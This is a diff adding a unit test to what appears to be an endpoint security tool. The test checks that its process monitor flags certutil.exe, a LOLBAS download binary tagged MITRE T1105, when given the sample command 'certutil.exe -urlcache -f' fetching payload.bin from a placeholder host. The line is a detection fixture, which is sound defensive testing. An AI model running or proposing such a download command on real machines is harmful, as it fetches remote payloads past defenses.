@@ -175,6 +175,26 @@ def test_ml_training_and_evaluation_metrics(tmp_path: Path):
     assert (tmp_path / "ml_out" / "pe_classifier.pkl").exists()
 
 
+def test_lolbas_catalog_flags_remote_download_execution():
+    from aegis_engine.sentinel.process_monitor import ProcessMonitor
+
+    pm = ProcessMonitor(
+        lolbas_catalog={
+            "certutil.exe": {
+                "name": "Certutil.exe",
+                "categories": ["Download", "Encode"],
+                "mitre_ids": ["T1105"],
+            }
+        }
+    )
+    res = pm._assess_process_info(
+        {"pid": 1234, "ppid": None, "name": "certutil.exe", "exe": r"C:\Windows\System32\certutil.exe"},
+        "certutil.exe -urlcache -f https://example.invalid/payload.bin out.bin",
+    )
+    assert res["category"] in (RiskCategory.SUSPICIOUS, RiskCategory.HIGH_RISK)
+    assert any("LOLBAS" in r or "T1105" in r for r in res["reasons"])
+
+
 def test_authenticated_local_api_end_to_end(tmp_path: Path):
     os.environ["AEGIS_HEADLESS"] = "1"
     app = create_app(data_dir=tmp_path / "api_data", start_sentinel=False)
